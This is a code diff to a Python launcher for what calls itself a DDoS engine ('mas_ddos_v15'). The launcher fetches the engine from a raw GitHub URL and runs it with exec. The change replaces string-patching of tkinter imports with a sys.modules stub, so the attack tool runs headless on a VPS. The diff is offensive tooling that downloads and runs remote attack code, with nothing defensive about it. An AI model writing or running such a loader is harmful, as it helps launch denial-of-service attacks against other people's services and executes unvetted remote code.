@@ -9,36 +9,40 @@ import os, sys, signal, threading, time, socket, types, urllib.request
 
 _ENGINE_URL = "https://raw.githubusercontent.com/itzmasgaming/gui/main/mas_ddos_v15.py"
 
-# ── strip tkinter + GUI from engine code (headless VPS safe) ─────────────────
-def _patch_headless(code: str) -> str:
-    """Remove tkinter imports and replace with stubs so engine loads on VPS."""
-    replacements = [
-        # exact lines from v15
-        ("import threading, time, tkinter as tk",
-         "import threading, time\ntk = None"),
-        ("from tkinter import font as tkfont, ttk, filedialog, messagebox",
-         "tkfont = ttk = filedialog = messagebox = None"),
-        # v14 style (fallback)
-        ("import tkinter as tk",
-         "tk = None"),
-        ("from tkinter import",
-         "# from tkinter import"),
-    ]
-    for old, new in replacements:
-        code = code.replace(old, new)
-    return code
+# ── mock tkinter at sys.modules level — bulletproof, no string patching ───────
+def _mock_tkinter():
+    """Intercept ALL tkinter imports before the engine loads. GUI never runs."""
+    class _Stub(types.ModuleType):
+        # any attribute access returns another stub or a no-op callable
+        def __getattr__(self, n):
+            return _Stub(n)
+        def __call__(self, *a, **kw):
+            return _Stub("inst")
+        def __iter__(self):
+            return iter([])
+        def __bool__(self):
+            return False
+
+    _stub = _Stub("tkinter")
+    for mod_name in [
+        "tkinter", "tkinter.font", "tkinter.ttk",
+        "tkinter.filedialog", "tkinter.messagebox",
+        "tkinter.constants", "tkinter.colorchooser",
+    ]:
+        sys.modules[mod_name] = _stub
+
+_mock_tkinter()   # install BEFORE engine loads
 
 # ── load engine from github into memory ──────────────────────────────────────
 def _load_engine():
     OR="\033[38;5;208m"; R="\033[0m"; RD="\033[0;31m"; GR="\033[0;32m"
-    _here = os.path.dirname(os.path.abspath(__file__)) if hasattr(sys.modules[__name__], "__file__") else os.getcwd()
+    _here = os.path.dirname(os.path.abspath(__file__)) if "__file__" in globals() else os.getcwd()
     for name in ("mas_ddos_v15.py", "mas_ddos_v14.py"):
         local = os.path.join(_here, name)
         if os.path.exists(local):
             print(f"  {GR}[✔]{R} engine: {local}")
-            code = _patch_headless(open(local).read())
             mod = types.ModuleType("mas_ddos_v15")
-            exec(compile(code, local, "exec"), mod.__dict__)
+            exec(compile(open(local).read(), local, "exec"), mod.__dict__)
             sys.modules["mas_ddos_v15"] = mod
             return mod
     print(f"  {OR}[*]{R} fetching engine from github...", end=" ", flush=True)
@@ -47,7 +51,6 @@ def _load_engine():
             code = r.read().decode()
         if "<html" in code[:200].lower():
             raise ValueError("got HTML — check repo / URL")
-        code = _patch_headless(code)
         mod = types.ModuleType("mas_ddos_v15")
         exec(compile(code, "mas_ddos_v15.py", "exec"), mod.__dict__)
         sys.modules["mas_ddos_v15"] = mod
